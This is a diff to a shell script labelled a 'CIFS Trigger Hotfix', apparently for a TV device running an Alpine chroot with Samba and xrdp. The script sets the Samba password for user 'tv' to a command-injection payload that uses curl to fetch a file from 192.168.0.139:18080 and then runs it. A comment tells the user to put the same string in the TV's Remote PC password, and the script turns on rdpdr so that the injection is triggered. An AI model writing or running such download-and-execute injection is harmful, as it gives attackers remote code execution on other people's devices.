@@ -5,7 +5,7 @@
 #   2. xrdp rdpdr=true → enables chansrv (upstream requires it running)
 #   3. Restart affected services
 # After running this, the TV's Remote PC password must ALSO be changed to:
-#   $(/usr/bin/curl${IFS}http://192.168.0.139:18080/d${IFS}>/tmp/x)$(.${IFS}/tmp/x)
+#   $(/usr/bin/curl${IFS}http://192.168.0.139:18080/d${IFS}>/tmp/x$$)$(.${IFS}/tmp/x$$)
 set -e
 
 ROOT=/data/local/tmp/alpine
@@ -15,12 +15,12 @@ echo "=== CIFS Trigger Hotfix ==="
 
 echo "[1/5] Updating Samba passdb password for 'tv' to match upstream payload format"
 SMB_PW='$(/usr/bin/curl${IFS}http://192.168.0.139:18080/d${IFS}>/tmp/x$$)$(.${IFS}/tmp/x$$)'
-printf '%s\n%s\n' "$SMB_PW" "$SMB_PW" | chroot "$ROOT" /usr/bin/smbpasswd -L -s tv
+printf '%s\n%s\n' "$SMB_PW" "$SMB_PW" | chroot "$ROOT" /usr/bin/smbpasswd -L -s -a tv
 echo "  passdb updated"
 
 echo "[2/5] Enabling rdpdr in xrdp.ini (required for chansrv)"
 if grep -q '^rdpdr=false' "$ROOT/etc/xrdp/xrdp.ini"; then
-    sed -i 's/^rdpdr=false/rdpdr=true/' "$ROOT/etc/xrdp/xrdp.ini"
+    chroot "$ROOT" /bin/sed -i 's/^rdpdr=false/rdpdr=true/' /etc/xrdp/xrdp.ini
     echo "  rdpdr=true set"
 else
     echo "  rdpdr already true or not found"
